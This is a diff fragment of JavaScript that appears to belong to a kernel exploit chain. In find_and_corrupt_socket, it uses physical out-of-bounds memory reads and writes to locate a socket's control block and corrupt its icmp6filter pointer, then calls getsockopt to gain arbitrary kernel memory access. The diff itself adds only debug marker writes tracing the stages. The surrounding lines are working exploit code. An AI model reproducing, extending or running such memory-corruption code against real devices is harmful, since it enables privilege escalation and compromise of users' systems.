@@ -1244,14 +1244,17 @@
     mlock_dict[address] = undefined;
   }
   function find_and_corrupt_socket(memory_object, seeking_offset, read_buffer, write_buffer, target_inp_gencnt_list, do_read = true) {
+    uwrite64(_marker_surface + 0x3F60n, 0x4641435300000000n); // "FACS" — entry
     if (do_read) {
       physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
     }
+    uwrite64(_marker_surface + 0x3F60n, 0x4641433100000000n); // "FAC1" — after read
     let search_start_idx = 0n;
     let target_found = false;
     let pcb_start_offset = 0n;
     let icmp6filt_offset = 0x148n;
     let found = 0n;
+    uwrite64(_marker_surface + 0x3F60n, 0x4641433200000000n); // "FAC2" — before memmem loop
     do {
       found = memmem(read_buffer + search_start_idx, oob_size - search_start_idx, executable_name, strlen(executable_name));
       uwrite64(_marker_surface + 0x3F10n, found);
@@ -1265,6 +1268,7 @@
       }
       search_start_idx += 0x400n;
     } while (found != 0n && search_start_idx < oob_size);
+    uwrite64(_marker_surface + 0x3F60n, 0x4641433300000000n); // "FAC3" — after memmem loop
     if (target_found) {
       LOG("[+] pcb_start_offset: " + pcb_start_offset.hex());
       let target_inp_gencnt = uread64(read_buffer + pcb_start_offset + 0x78n);
@@ -1302,6 +1306,7 @@
       uwrite64(write_buffer + pcb_start_offset + icmp6filt_offset + 0x8n, 0n);
       LOG("[+] Corrupting icmp6filter pointer...");
       uwrite64(_marker_surface + 0x3F10n, 0x4352505400000000n); // "CRPT"
+      uwrite64(_marker_surface + 0x3F60n, 0x4641433400000000n); // "FAC4" — before corrupt loop
       while (true) {
         physical_oob_write_mo(memory_object, seeking_offset, oob_size, oob_offset, write_buffer);
         physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
@@ -1311,6 +1316,7 @@
           break;
         }
       }
+      uwrite64(_marker_surface + 0x3F60n, 0x4641433500000000n); // "FAC5" — after corrupt loop
       let sock = fileport_makefd(socket_ports[control_socket_idx]);
       uwrite64(_marker_surface + 0x3F10n, 0x47534b4f00000000n); // "GSKO"
       let res = getsockopt(sock, IPPROTO_ICMPV6, ICMP6_FILTER, getsockopt_read_data, get_bigint_addr(getsockopt_read_length));
